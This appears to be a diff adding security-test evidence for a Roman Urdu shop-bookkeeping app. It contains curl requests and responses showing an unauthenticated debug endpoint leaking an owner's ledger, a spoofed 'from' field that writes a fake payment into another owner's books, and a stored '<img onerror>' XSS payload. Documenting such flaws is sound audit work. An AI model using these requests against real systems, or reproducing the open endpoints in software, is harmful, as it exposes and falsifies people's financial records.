@@ -1,0 +1,24 @@
+# 4a. Shop data of owner 923001234567 requested WITHOUT any credentials
+$ curl -sS -i http://localhost:3100/api/debug/923001234567
+HTTP/1.1 200 OK
+Vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch, Accept-Encoding
+content-type: application/json
+Date: Tue, 22 Dec 2026 11:04:22 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+{"products":[{"name":"flour","display_name":"aata","unit":"kg","stock_qty":45,"sale_price":120,"avg_cost":100}],"parties":[{"display_name":"Ali","kind":"customer","balance":600}],"transactions":[{"id":2,"kind":"sale","quantity":5,"unit_price":120,"amount":600,"payment_mode":"credit","voided":0,"raw_text":"Ali ko 5 kilo aata 120 rupay kilo udhaar diya <img src=x onerror=alert(1)>","created_at":"2026-12-22T11:03:58.088Z"},{"id":1,"kind":"purchase","quantity":50,"unit_price":100,"amount":5000,"payment_mode":"cash","voided":0,"raw_text":"50 kilo aata 100 rupay kilo khareeda","created_at":"2026-12-22T11:03:57.878Z"}]}
+
+# 4b. Attacker writes a fake sale into owner 923001234567's books by choosing 'from'
+$ curl -sS -i -X POST http://localhost:3100/api/simulate/text -H Content-Type: application/json -d {"from":"923001234567","text":"Ali ne 500 rupay wapas diye"}
+HTTP/1.1 200 OK
+Vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch, Accept-Encoding
+content-type: application/json
+Date: Tue, 22 Dec 2026 11:04:22 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+{"transcript":"Ali ne 500 rupay wapas diye","text":"✅ Ali se Rs 500 wusool darj. Ab Ali ka baqaya udhaar Rs 100 hai.","intent":{"intent":"receive_payment","language":"roman_urdu","product":null,"quantity":null,"unit":null,"unit_price":null,"total_amount":500,"party_name":"Ali","payment_mode":null,"expense_category":null,"stock_mode":null,"report_period":null,"report_type":null,"confidence":0.85,"parser":"rules"},"outcome":{"status":"done","message":"✅ Ali se Rs 500 wusool darj. Ab Ali ka baqaya udhaar Rs 100 hai.","transactionId":3}}
+
